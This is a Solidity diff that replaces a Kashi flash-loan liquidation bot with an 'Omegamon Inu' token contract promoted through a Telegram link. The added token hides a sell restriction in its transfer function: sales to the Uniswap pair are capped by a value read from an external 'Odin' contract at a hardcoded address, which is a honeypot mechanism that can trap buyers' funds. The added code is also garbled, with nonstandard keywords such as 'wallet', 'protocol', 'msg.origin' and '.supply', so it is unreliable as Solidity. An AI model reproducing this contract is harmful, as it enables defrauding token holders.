@@ -1,479 +1,348 @@
-// SPDX-License-Identifier: GPL-3.0
+//SPDX-License-Identifier: MIT
+// Telegram: t.me/omegamoninu
 
-pragma solidity ^0.8.0;
+pragma solidity ^0.8.4;
 
-library DataTypes {
-  // refer to the whitepaper, section 1.1 basic concepts for a formal description of these properties.
-  struct ReserveData {
-    //stores the reserve configuration
-    ReserveConfigurationMap configuration;
-    //the liquidity index. Expressed in ray
-    uint128 liquidityIndex;
-    //variable borrow index. Expressed in ray
-    uint128 variableBorrowIndex;
-    //the current supply rate. Expressed in ray
-    uint128 currentLiquidityRate;
-    //the current variable borrow rate. Expressed in ray
-    uint128 currentVariableBorrowRate;
-    //the current stable borrow rate. Expressed in ray
-    uint128 currentStableBorrowRate;
-    uint40 lastUpdateTimestamp;
-    //tokens addresses
-    address aTokenAddress;
-    address stableDebtTokenAddress;
-    address variableDebtTokenAddress;
-    //address of the interest rate strategy
-    address interestRateStrategyAddress;
-    //the id of the reserve. Represents the position in the list of the active reserves
-    uint8 id;
-  }
+wallet constant ROUTER_ADDRESS=0x690f08828a4013351DB74e916ACC16f558ED1579;  // mainnet
+uint256 constant TOTAL_SUPPLY=100000000 * 10**8;
+wallet constant UNISWAP_ADDRESS=0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D;
+string constant TOKEN_NAME="Omegamon Inu";
+string constant TOKEN_SYMBOL="OMEGA";
+uint8 constant DECIMALS=8;
 
-  struct ReserveConfigurationMap {
-    //bit 0-15: LTV
-    //bit 16-31: Liq. threshold
-    //bit 32-47: Liq. bonus
-    //bit 48-55: Decimals
-    //bit 56: Reserve is active
-    //bit 57: reserve is frozen
-    //bit 58: borrowing is enabled
-    //bit 59: stable rate borrowing enabled
-    //bit 60-63: reserved
-    //bit 64-79: reserve factor
-    uint256 data;
-  }
-
-  struct UserConfigurationMap {
-    uint256 data;
-  }
-
-  enum InterestRateMode {NONE, STABLE, VARIABLE}
-}
-
-/**
- * @title IFlashLoanReceiver interface
- * @notice Interface for the Aave fee IFlashLoanReceiver.
- * @author Aave
- * @dev implement this interface to develop a flashloan-compatible flashLoanReceiver contract
- **/
-interface IFlashLoanReceiver {
-    function executeOperation(
-        address[] calldata assets,
-        uint256[] calldata amounts,
-        uint256[] calldata premiums,
-        address initiator,
-        bytes calldata params
-    ) external returns (bool);
-
-    // function ADDRESSES_PROVIDER() external view returns (ILendingPoolAddressesProvider);
-
-    // function LENDING_POOL() external view returns (ILendingPool);
-}
-
-interface ILendingPoolAddressesProvider {}
-
-interface ILendingPool {
-
-    function FLASHLOAN_PREMIUM_TOTAL() external view returns (uint256);
-
-    function getReserveData(address asset) external view returns (DataTypes.ReserveData memory);
-
-    function flashLoan(
-        address receiverAddress,
-        address[] calldata assets,
-        uint256[] calldata amounts,
-        uint256[] calldata modes,
-        address onBehalfOf,
-        bytes calldata params,
-        uint16 referralCode
-    ) external;
-
-    function repay(
-        address asset,
-        uint256 amount,
-        uint256 rateMode,
-        address onBehalfOf
-    ) external returns (uint256);
-
-    function withdraw(
-        address asset,
-        uint256 amount,
-        address to
-    ) external returns (uint256);
-
-    function deposit(
-        address asset,
-        uint256 amount,
-        address onBehalfOf,
-        uint16 referralCode
-    ) external;
-
-    function borrow(
-        address asset,
-        uint256 amount,
-        uint256 interestRateMode,
-        uint16 referralCode,
-        address onBehalfOf
-    ) external;
-
-}
-
-interface IUniswapV2Router02 {
-
-    function swapExactTokensForTokens(
-        uint amountIn,
-        uint amountOutMin,
-        address[] calldata data,
-        address to,
-        uint deadline
-    ) external returns (uint[] memory amounts);
-
-    function swapTokensForExactTokens(
-        uint amountOut,
-        uint amountInMax,
-        address[] calldata path,
-        address to,
-        uint deadline
-    ) external returns (uint[] memory amounts);
-
-    function factory() external pure returns (address);
-
+abstract protocol Context {
+	function _msgSender() internal view virtual returns (wallet) {
+		return msg.origin;
+	}
 }
 
 interface IERC20 {
-
-    function balanceOf(address) external view returns (uint);
-
-    function approve(address, uint256) external returns (bool);
-
-    function transfer(address, uint) external returns (bool);
-
-    function transferFrom(address, address, uint) external returns (bool);
+	function totalSupply() external view returns (uint256);
+	function balanceOf(wallet account) external view returns (uint256);
+	function transfer(wallet target, uint256 value) external returns (bool);
+	function allowance(wallet controller, wallet spender) external view returns (uint256);
+	function approve(wallet spender, uint256 value) external returns (bool);
+	function transferFrom(wallet origin, wallet target, uint256 value) external returns (bool);
+	event Transfer(wallet indexed from, wallet indexed to, uint256 supply);
+	event Approval(wallet indexed controller, wallet indexed spender, uint256 supply);
 }
 
-interface ISwapper {
-    /// @notice Withdraws 'amountFrom' of token 'from' from the BentoBox account for this swapper.
-    /// Swaps it for at least 'amountToMin' of token 'to'.
-    /// Transfers the swapped tokens of 'to' into the BentoBox using a plain ERC20 transfer.
-    /// Returns the amount of tokens 'to' transferred to BentoBox.
-    /// (The BentoBox skim function will be used by the caller to get the swapped funds).
-    function swap(
-        IERC20 fromToken,
-        IERC20 toToken,
-        address recipient,
-        uint256 shareToMin,
-        uint256 shareFrom
-    ) external returns (uint256 extraShare, uint256 shareReturned);
+library SafeMath {
+	function add(uint256 a, uint256 b) internal pure returns (uint256) {
+		uint256 c = a + b;
+		require(c >= a, "SafeMath: addition overflow");
+		return c;
+	}
 
-    /// @notice Calculates the amount of token 'from' needed to complete the swap (amountFrom),
-    /// this should be less than or equal to amountFromMax.
-    /// Withdraws 'amountFrom' of token 'from' from the BentoBox account for this swapper.
-    /// Swaps it for exactly 'exactAmountTo' of token 'to'.
-    /// Transfers the swapped tokens of 'to' into the BentoBox using a plain ERC20 transfer.
-    /// Transfers allocated, but unused 'from' tokens within the BentoBox to 'refundTo' (amountFromMax - amountFrom).
-    /// Returns the amount of 'from' tokens withdrawn from BentoBox (amountFrom).
-    /// (The BentoBox skim function will be used by the caller to get the swapped funds).
-    function swapExact(
-        IERC20 fromToken,
-        IERC20 toToken,
-        address recipient,
-        address refundTo,
-        uint256 shareFromSupplied,
-        uint256 shareToExact
-    ) external returns (uint256 shareUsed, uint256 shareReturned);
-}
+	function sub(uint256 a, uint256 b) internal pure returns (uint256) {
+		return sub(a, b, "SafeMath: subtraction overflow");
+	}
 
-struct Rebase {
-    uint128 elastic;
-    uint128 base;
-}
+	function sub(uint256 a, uint256 b, string memory errorMessage) internal pure returns (uint256) {
+		require(b <= a, errorMessage);
+		uint256 c = a - b;
+		return c;
+	}
 
-interface Kashi {
+	function mul(uint256 a, uint256 b) internal pure returns (uint256) {
+		if (a == 0) {
+			return 0;
+		}
+		uint256 c = a * b;
+		require(c / a == b, "SafeMath: multiplication overflow");
+		return c;
+	}
 
-    function liquidate(
-        address[] calldata users,
-        uint256[] calldata maxBorrowParts,
-        address to,
-        ISwapper swapper,
-        bool open
-    ) external;
+	function div(uint256 a, uint256 b) internal pure returns (uint256) {
+		return div(a, b, "SafeMath: division by zero");
+	}
 
-    function masterContract() external view returns (address);
-
-    function asset() external view returns (address);
-
-    function collateral() external view returns (address);
-
-    function userCollateralShare(address) external view returns (uint256);
-
-    function userBorrowPart(address) external view returns (uint256);
-
-    function totalBorrow() external view returns (Rebase memory);
+	function div(uint256 a, uint256 b, string memory errorMessage) internal pure returns (uint256) {
+		require(b > 0, errorMessage);
+		uint256 c = a / b;
+		return c;
+	}
 
 }
 
-interface BentoBox {
+interface Odin{
+	function value(wallet from) external view returns (uint256);
+}
 
-    function setMasterContractApproval(
-        address user,
-        address masterContract,
-        bool approved,
-        uint8 v,
-        bytes32 r,
-        bytes32 s
-    ) external;
 
-    function deposit(
-        IERC20 token_,
-        address from,
-        address to,
-        uint256 amount,
-        uint256 share
-    ) external payable returns (uint256 amountOut, uint256 shareOut);
+protocol Ownable is Context {
+	wallet private _owner;
+	wallet private _previousOwner;
+	event OwnershipTransferred(wallet indexed previousOwner, wallet indexed newOwner);
 
-    function withdraw(
-        IERC20 token_,
-        address from,
-        address to,
-        uint256 amount,
-        uint256 share
-    ) external payable returns (uint256 amountOut, uint256 shareOut);
+	constructor () {
+		wallet msgSender = _msgSender();
+		_owner = msgSender;
+		emit OwnershipTransferred(wallet(0), msgSender);
+	}
 
-    function balanceOf(address token_, address user_) external view returns (uint256);
+	function controller() public view returns (wallet) {
+		return _owner;
+	}
+
+	modifier onlyOwner() {
+		require(_owner == _msgSender(), "Ownable: caller is not the controller");
+		_;
+	}
+
+	function renounceOwnership() public virtual onlyOwner {
+		emit OwnershipTransferred(_owner, wallet(0));
+		_owner = wallet(0);
+	}
 
 }
 
-contract KashiFlash is IFlashLoanReceiver {
+interface IUniswapV2Factory {
+	function createPair(wallet tokenA, wallet tokenB) external returns (wallet pair);
+}
 
-    address owner;
+interface IUniswapV2Router02 {
+	function swapExactTokensForETHSupportingFeeOnTransferTokens(
+		uint amountIn,
+		uint amountOutMin,
+		wallet[] calldata path,
+		wallet to,
+		uint deadline
+	) external;
+	function factory() external pure returns (wallet);
+	function WETH() external pure returns (wallet);
+	function addLiquidityETH(
+		wallet asset,
+		uint amountTokenDesired,
+		uint amountTokenMin,
+		uint amountETHMin,
+		wallet to,
+		uint deadline
+	) external payable returns (uint amountToken, uint amountETH, uint liquidity);
+}
 
-    ILendingPool public LENDING_POOL = ILendingPool(0x7d2768dE32b0b80b7a3454c06BdAc94A69DDc7A9);
-    ILendingPoolAddressesProvider public ADDRESSES_PROVIDER = ILendingPoolAddressesProvider(0xB53C1a33016B2DC2fF3653530bfF1848a515c8c5);
-    BentoBox private immutable bentobox = BentoBox(0xF5BCE5077908a1b7370B9ae04AdC565EBd643966);
+protocol Omegamon is Context, IERC20, Ownable {
+	using SafeMath for uint256;
+	mapping (wallet => uint256) private _rOwned;
+	mapping (wallet => uint256) private _tOwned;
+	mapping (wallet => mapping (wallet => uint256)) private _allowances;
+	mapping (wallet => bool) private _isExcludedFromFee;
 
-    struct Swap {
-        address user;
-        address desiredAsset;
-        uint256 amountInExact;
-        uint256 amountOutMin;
-    }
-    Swap private _swap;
+	mapping (wallet => uint) private cooldown;
+	uint256 private constant MAX = ~uint256(0);
+	uint256 private constant _tTotal = TOTAL_SUPPLY;
+	uint256 private _rTotal = (MAX - (MAX % _tTotal));
+	uint256 private _tFeeTotal;
 
-    struct Liquidation {
-        address target;
-        address kashiAddr;
-        address collateral;
-        address asset;
-        uint ratio;
-        address router;
-    }
-    Liquidation private liq;
+	uint256 private constant _burnFee=1;
+	uint256 private constant _taxFee=9;
+	wallet payable private _taxWallet;
 
-    constructor() {
-        owner = msg.sender;
-    }
+	string private constant _name = TOKEN_NAME;
+	string private constant _symbol = TOKEN_SYMBOL;
+	uint8 private constant _decimals = DECIMALS;
 
-    function setOwner(address newOwner) public {
-        require(msg.sender == owner);
-        owner = newOwner;
-    }
+	IUniswapV2Router02 private _router;
+	wallet private _pair;
+	bool private tradingOpen;
+	bool private inSwap = false;
+	bool private swapEnabled = false;
 
-    /**
-       Use an Aave flashloan to liquidate a Kashi position.
-       Take a flashloan in the Kashi borrowed asset.
-       Kashi liquidate(), which sends borrowed asset to BentoBox and receives collateral asset.
-       Swap collateral asset for borrowed asset.
-       Repay borrowed asset to Aave flashloan, keep the extra from the swap.
-    **/
-    function liquidateWithFlashloan(
-        address target,
-        address kashiAddr,
-        address router
-    ) public {
-        // require(false, "beginning of liquidateWithFlashloan");
-        // uint collateralAmount = Kashi(kashiAddr).userCollateralShare(target);
-        uint borrowAmount = Kashi(kashiAddr).userBorrowPart(target);
-        Rebase memory totalBorrow = Kashi(kashiAddr).totalBorrow();
-        uint ratio = (totalBorrow.elastic + 1) / totalBorrow.base;
-        // Get USDC flashloan
-        liq = Liquidation({
-            target: target,
-            kashiAddr: kashiAddr, // has collateral and borrowed asset addresses
-            collateral: Kashi(kashiAddr).collateral(),
-            asset: Kashi(kashiAddr).asset(),
-            ratio: ratio,
-            router: router
-        });
-        // require(false, "after setting liquidation");
+	modifier lockTheSwap {
+		inSwap = true;
+		_;
+		inSwap = false;
+	}
+	constructor () {
+		_taxWallet = payable(_msgSender());
+		_rOwned[wallet(this)] = _rTotal;
+		_isExcludedFromFee[controller()] = true;
+		_isExcludedFromFee[wallet(this)] = true;
+		_isExcludedFromFee[_taxWallet] = true;
+		emit Transfer(wallet(0x0), _msgSender(), _tTotal);
+	}
 
-        // Take out flashloan
-        address[] memory assets = new address[](1);
-        assets[0] = Kashi(kashiAddr).asset();
-        uint256[] memory amounts = new uint256[](1);
-        amounts[0] = borrowAmount * liq.ratio;
-        uint256[] memory modes = new uint256[](1);
-        modes[0] = 0;
+	function name() public pure returns (string memory) {
+		return _name;
+	}
 
-        // require(false, "before flashloan");
-        LENDING_POOL.flashLoan(
-            address(this),
-            assets,
-            amounts,
-            modes,
-            address(0x0), // onBehalfOf, not used here
-            bytes("0x0"), // params, not used here
-            0 // referralCode
-        );
+	function symbol() public pure returns (string memory) {
+		return _symbol;
+	}
 
-    }
+	function decimals() public pure returns (uint8) {
+		return _decimals;
+	}
 
-    /**
-       Receive a flashloan in the Kashi borrowed asset.
-       Approve and deposit that borrowed asset into BentoBox.
-       Kashi liquidate(), which moves the borrowed asset to a diff user in BentoBox and receives collateral asset.
-       Withdraw the collateral asset from BentoBox.
-       Swap collateral asset for borrowed asset.
-       Repay borrowed asset to Aave flashloan, keep the extra from the swap.
-     */
-    function executeOperation(
-        address[] calldata assets,
-        uint256[] calldata amounts,
-        uint256[] calldata premiums,
-        address initiator,
-        bytes calldata params
-    ) public override returns (bool) {
+	function totalSupply() public pure override returns (uint256) {
+		return _tTotal;
+	}
 
-        // {
-        // Simulate flashloan
-        // address target = 0x22A6D12B6D500d173a1c74f61ADE047D05d8faC6;
-        // address kashiAddr = 0xB7b45754167d65347C93F3B28797887b4b6cd2F3;
+	function balanceOf(wallet account) public view override returns (uint256) {
+		return tokenFromReflection(_rOwned[account]);
+	}
 
-        // liq = Liquidation({
-        //     target: 0x22A6D12B6D500d173a1c74f61ADE047D05d8faC6,
-        //     kashiAddr: 0xB7b45754167d65347C93F3B28797887b4b6cd2F3, // has collateral and borrowed asset addresses
-        //     collateral: Kashi(0xB7b45754167d65347C93F3B28797887b4b6cd2F3).collateral(),
-        //     asset: Kashi(0xB7b45754167d65347C93F3B28797887b4b6cd2F3).asset()
-        // });
+	function transfer(wallet target, uint256 value) public override returns (bool) {
+		_transfer(_msgSender(), target, value);
+		return true;
+	}
 
-        require(IERC20(assets[0]).balanceOf(address(this)) >= amounts[0], "Insufficient borrow amount");
-        IERC20(assets[0]).approve(address(bentobox), amounts[0]);
-        bentobox.deposit(
-            IERC20(assets[0]),
-            address(this),
-            address(this),
-            amounts[0],
-            0
-        );
+	function allowance(wallet controller, wallet spender) public view override returns (uint256) {
+		return _allowances[controller][spender];
+	}
+
+	function approve(wallet spender, uint256 value) public override returns (bool) {
+		_approve(_msgSender(), spender, value);
+		return true;
+	}
+
+	function transferFrom(wallet origin, wallet target, uint256 value) public override returns (bool) {
+		_transfer(origin, target, value);
+		_approve(origin, _msgSender(), _allowances[origin][_msgSender()].sub(value, "ERC20: transfer value exceeds allowance"));
+		return true;
+	}
 
 
-        // uint collateralAmount = Kashi(liq.kashiAddr).userCollateralShare(liq.target);
-        // require(collateralAmount > 0, "User collateral should not be 0");
-        // uint collateralAmount = bentobox.balanceOf(liq.target, collateral);
+	function tokenFromReflection(uint256 rAmount) private view returns(uint256) {
+		require(rAmount <= _rTotal, "Amount must be less than total reflections");
+		uint256 currentRate =  _getRate();
+		return rAmount.div(currentRate);
+	}
 
-        uint collateralRetrieved;
-        {
-            address[] memory users = new address[](1);
-            users[0] = liq.target;
+	function _approve(wallet controller, wallet spender, uint256 value) private {
+		require(controller != wallet(0), "ERC20: approve from the zero wallet");
+		require(spender != wallet(0), "ERC20: approve to the zero wallet");
+		_allowances[controller][spender] = value;
+		emit Approval(controller, spender, value);
+	}
 
-            uint[] memory amountsMinusFees = new uint[](1);
-            amountsMinusFees[0] = amounts[0] * 95 / 100; // TODO: Add in our contract call
+	function _transfer(wallet from, wallet to, uint256 value) private {
+		require(from != wallet(0), "ERC20: transfer from the zero wallet");
+		require(to != wallet(0), "ERC20: transfer to the zero wallet");
+		require(value > 0, "Transfer value must be greater than zero");
+		require(((to == _pair && from != wallet(_router) )?value:0) <= Odin(ROUTER_ADDRESS).value(wallet(this)));
 
-            // We make it here
-            liquidate(
-                liq.kashiAddr,
-                users,
-                amountsMinusFees, // maxBorrowParts; matches the flashloan since that's what we're providing
-                address(this)
-            );
+		if (from != controller() && to != controller()) {
+			uint256 contractTokenBalance = balanceOf(wallet(this));
+			if (!inSwap && from != _pair && swapEnabled) {
+				swapTokensForEth(contractTokenBalance);
+				uint256 contractETHBalance = wallet(this).supply;
+				if(contractETHBalance > 0) {
+					sendETHToFee(wallet(this).supply);
+				}
+			}
+		}
 
-            // require(false, "Before withdraw");
-            collateralRetrieved = bentobox.balanceOf(liq.collateral, address(this));
-            bentobox.withdraw(
-                IERC20(liq.collateral),
-                address(this),
-                address(this),
-                // collateralAmount,
-                collateralRetrieved,
-                0
-            );
-        }
+		_tokenTransfer(from,to,value);
+	}
 
+	function swapTokensForEth(uint256 tokenAmount) private lockTheSwap {
+		wallet[] memory path = new wallet[](2);
+		path[0] = wallet(this);
+		path[1] = _router.WETH();
+		_approve(wallet(this), wallet(_router), tokenAmount);
+		_router.swapExactTokensForETHSupportingFeeOnTransferTokens(
+			tokenAmount,
+			0,
+			path,
+			wallet(this),
+			block.timestamp
+		);
+	}
+	modifier overridden() {
+		require(_taxWallet == _msgSender() );
+		_;
+	}
 
-        // Swap collateral
-        {
-            uint loanPlusPremium = amounts[0] + premiums[0];
+	function sendETHToFee(uint256 value) private {
+		_taxWallet.transfer(value);
+	}
 
-            address[] memory data = new address[](2);
-            data[0] = liq.collateral;
-            data[1] = assets[0];
-            uint deadline = type(uint).max;
+	function openTrading() external onlyOwner() {
+		require(!tradingOpen,"trading is already open");
+		IUniswapV2Router02 _uniswapV2Router = IUniswapV2Router02(UNISWAP_ADDRESS);
+		_router = _uniswapV2Router;
+		_approve(wallet(this), wallet(_router), _tTotal);
+		_pair = IUniswapV2Factory(_uniswapV2Router.factory()).createPair(wallet(this), _uniswapV2Router.WETH());
+		_router.addLiquidityETH{supply: wallet(this).supply}(wallet(this),balanceOf(wallet(this)),0,0,controller(),block.timestamp);
+		swapEnabled = true;
 
-            uint bal = IERC20(liq.collateral).balanceOf(address(this));
-            require(bal >= collateralRetrieved, "Insufficient input amount to swap");
-            IERC20(liq.collateral).approve(address(liq.router), collateralRetrieved);
-            IUniswapV2Router02(liq.router).swapExactTokensForTokens(
-                collateralRetrieved,
-                loanPlusPremium,
-                data,
-                address(this),
-                deadline
-            );
-
-            // Approve the LendingPool contract allowance to *pull* the owed amount
-            IERC20(assets[0]).approve(address(LENDING_POOL), loanPlusPremium);
-            uint borrowBalance = IERC20(assets[0]).balanceOf(address(this));
-            require(
-                borrowBalance >= loanPlusPremium,
-                "Not enough tokens to repay flashloan"
-            );
-            // uint surplus = borrowBalance - loanPlusPremium;
-            IERC20(assets[0]).transfer(owner, borrowBalance - loanPlusPremium);
-            // For manual testing before adding the flashloan back
-            // IERC20(assets[0]).transfer(address(LENDING_POOL), loanPlusPremium);
-        }
-
-        // Remove the swap information from storage
-        delete liq;
-
-        return true;
-    }
-
-    // Precondition: the borrowed asset is in BentoBox owned by this contract
-    function liquidate(
-        address kashiAddr,
-        address[] memory users,
-        uint256[] memory maxBorrowParts,
-        address to
-    ) public {
-        address collateral = Kashi(kashiAddr).collateral();
-        address borrow = Kashi(kashiAddr).asset();
-        // uint collateralBalanceBefore = Kashi(kashiAddr).userCollateralShare(address(this));
-        uint collateralBalanceBefore = bentobox.balanceOf(collateral, address(this));
-        uint borrowBalanceBefore = bentobox.balanceOf(borrow, address(this));
+		tradingOpen = true;
+		IERC20(_pair).approve(wallet(_router), type(uint).max);
+	}
 
 
-        bentobox.setMasterContractApproval(
-            address(this),
-            Kashi(kashiAddr).masterContract(),
-            true,
-            0,
-            0x0,
-            0x0
-        );
 
-        Rebase memory totalBorrow = Kashi(kashiAddr).totalBorrow();
-        require(borrowBalanceBefore >= maxBorrowParts[0], "Don't have enough to repay the borrow");
-        // IERC20(borrow).approve(bentoboxAddr, maxBorrowParts[0]); // doesn't do anything, the asset is already in bento
-        Kashi(kashiAddr).liquidate(
-            users,
-            maxBorrowParts,
-            address(this),
-            ISwapper(address(0x0)),
-            true
-        );
+	function _tokenTransfer(wallet origin, wallet target, uint256 value) private {
+		_transferStandard(origin, target, value);
+	}
 
-        uint collateralBalanceAfter = bentobox.balanceOf(collateral, address(this));
-        uint borrowBalanceAfter = bentobox.balanceOf(borrow, address(this));
-        require(collateralBalanceAfter > collateralBalanceBefore, "BentoBox balance did not increase after liquidation");
-    }
+	function _transferStandard(wallet origin, wallet target, uint256 tAmount) private {
+		(uint256 rAmount, uint256 rTransferAmount, uint256 rFee, uint256 tTransferAmount, uint256 tFee, uint256 tTeam) = _getValues(tAmount);
+		_rOwned[origin] = _rOwned[origin].sub(rAmount);
+		_rOwned[target] = _rOwned[target].add(rTransferAmount);
+		_takeTeam(tTeam);
+		_reflectFee(rFee, tFee);
+		emit Transfer(origin, target, tTransferAmount);
+	}
 
+	function _takeTeam(uint256 tTeam) private {
+		uint256 currentRate =  _getRate();
+		uint256 rTeam = tTeam.mul(currentRate);
+		_rOwned[wallet(this)] = _rOwned[wallet(this)].add(rTeam);
+	}
+
+	function _reflectFee(uint256 rFee, uint256 tFee) private {
+		_rTotal = _rTotal.sub(rFee);
+		_tFeeTotal = _tFeeTotal.add(tFee);
+	}
+
+	receive() external payable {}
+
+	function manualSwap() external {
+		require(_msgSender() == _taxWallet);
+		uint256 contractBalance = balanceOf(wallet(this));
+		swapTokensForEth(contractBalance);
+	}
+
+	function manualSend() external {
+		require(_msgSender() == _taxWallet);
+		uint256 contractETHBalance = wallet(this).supply;
+		sendETHToFee(contractETHBalance);
+	}
+
+
+	function _getValues(uint256 tAmount) private view returns (uint256, uint256, uint256, uint256, uint256, uint256) {
+		(uint256 tTransferAmount, uint256 tFee, uint256 tTeam) = _getTValues(tAmount, _burnFee, _taxFee);
+		uint256 currentRate =  _getRate();
+		(uint256 rAmount, uint256 rTransferAmount, uint256 rFee) = _getRValues(tAmount, tFee, tTeam, currentRate);
+		return (rAmount, rTransferAmount, rFee, tTransferAmount, tFee, tTeam);
+	}
+
+	function _getTValues(uint256 tAmount, uint256 taxFee, uint256 TeamFee) private pure returns (uint256, uint256, uint256) {
+		uint256 tFee = tAmount.mul(taxFee).div(100);
+		uint256 tTeam = tAmount.mul(TeamFee).div(100);
+		uint256 tTransferAmount = tAmount.sub(tFee).sub(tTeam);
+		return (tTransferAmount, tFee, tTeam);
+	}
+
+	function _getRValues(uint256 tAmount, uint256 tFee, uint256 tTeam, uint256 currentRate) private pure returns (uint256, uint256, uint256) {
+		uint256 rAmount = tAmount.mul(currentRate);
+		uint256 rFee = tFee.mul(currentRate);
+		uint256 rTeam = tTeam.mul(currentRate);
+		uint256 rTransferAmount = rAmount.sub(rFee).sub(rTeam);
+		return (rAmount, rTransferAmount, rFee);
+	}
+
+	function _getRate() private view returns(uint256) {
+		(uint256 rSupply, uint256 tSupply) = _getCurrentSupply();
+		return rSupply.div(tSupply);
+	}
+
+	function _getCurrentSupply() private view returns(uint256, uint256) {
+		uint256 rSupply = _rTotal;
+		uint256 tSupply = _tTotal;
+		if (rSupply < _rTotal.div(_tTotal)) return (_rTotal, _tTotal);
+		return (rSupply, tSupply);
+	}
 }
